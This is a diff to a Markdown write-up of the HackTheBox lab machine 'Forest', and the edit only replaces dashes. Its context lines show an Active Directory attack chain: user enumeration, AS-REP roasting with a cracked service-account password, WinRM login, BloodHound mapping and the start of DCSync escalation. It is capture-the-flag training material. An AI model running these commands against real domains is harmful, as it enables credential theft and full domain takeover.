@@ -1,4 +1,4 @@
-# Forest — HackTheBox
+# Forest - HackTheBox
 
 | Field | Detail |
 |---|---|
@@ -7,7 +7,7 @@
 | OS | Windows Server (AD Domain Controller) |
 | Difficulty | Medium |
 | Date | April 2026 |
-| Result | Domain Admin — full DC compromise |
+| Result | Domain Admin - full DC compromise |
 
 ## Summary
 
@@ -44,7 +44,7 @@ impacket-GetADUsers -all -dc-ip 10.129.95.210 htb.local/
 ```
 
 Real users: sebastien, lucinda, **svc-alfresco**, andy, mark, santi.  
-`svc-alfresco` has `PasswordLastSet` updated same day — periodic auto-reset typical of service accounts.
+`svc-alfresco` has `PasswordLastSet` updated same day - periodic auto-reset typical of service accounts.
 
 ## AS-REP Roasting
 
@@ -55,7 +55,7 @@ john hash.txt --wordlist=/usr/share/wordlists/rockyou.txt
 # svc-alfresco : s3rvice
 ```
 
-## Initial Access — WinRM
+## Initial Access - WinRM
 
 ```bash
 evil-winrm -i 10.129.95.210 -u svc-alfresco -p s3rvice
@@ -63,7 +63,7 @@ whoami /all
 # Member of: BUILTIN\Account Operators
 ```
 
-## BloodHound — Privilege Path
+## BloodHound - Privilege Path
 
 ```bash
 bloodhound-python -u svc-alfresco -p s3rvice -d htb.local \
@@ -78,7 +78,7 @@ svc-alfresco → Service Accounts → Privileged IT Accounts
 →[WriteDACL]→ htb.local domain
 ```
 
-## Privilege Escalation — DCSync
+## Privilege Escalation - DCSync
 
 ```bash
 # Create user and add to Exchange Windows Permissions
